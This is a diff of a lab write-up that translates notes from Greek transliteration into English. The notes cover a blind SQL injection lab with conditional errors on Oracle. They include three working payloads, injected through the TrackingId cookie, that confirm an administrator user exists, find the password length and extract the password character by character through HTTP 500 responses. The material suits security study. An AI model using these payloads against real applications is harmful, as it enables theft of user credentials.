@@ -4,21 +4,21 @@
 
 ### Blind SQL injection with conditional errors
 
-**Μεθοδολογία:** Blind SQLi se Oracle mesw tou `TrackingId` cookie. Trigger conditional error me `CASE WHEN (condition) THEN TO_CHAR(1/0) ELSE ''` → HTTP 500 otan to condition einai true, 200 otan false. Vriskeis mikos password kai meta char-by-char me `SUBSTR()` + Intruder (a-z, 0-9), diavazontas to status 500.
+**Methodology:** Blind SQLi on Oracle via the `TrackingId` cookie. Trigger a conditional error with `CASE WHEN (condition) THEN TO_CHAR(1/0) ELSE ''` → HTTP 500 when the condition is true, 200 when false. Find the password length, then extract it char-by-char with `SUBSTR()` + Intruder (a-z, 0-9), reading the 500 status.
 
 **Payload(s):**
 
-Conditional error (true → 500, false → 200), epivevaiwnei administrator:
+Conditional error (true → 500, false → 200), confirms administrator exists:
 ```
 TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
 ```
 
-Mikos password (auksane >1, >2, ... mexri na fygei to error → 20):
+Password length (increase >1, >2, ... until the error disappears → 20):
 ```
 TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>1 THEN to_char(1/0) ELSE '' END FROM users WHERE username='administrator')||'
 ```
 
-Char-by-char me Intruder (offset=thesi, payload sta §§):
+Char-by-char with Intruder (offset = position, payload in §§):
 ```
 TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
 ```
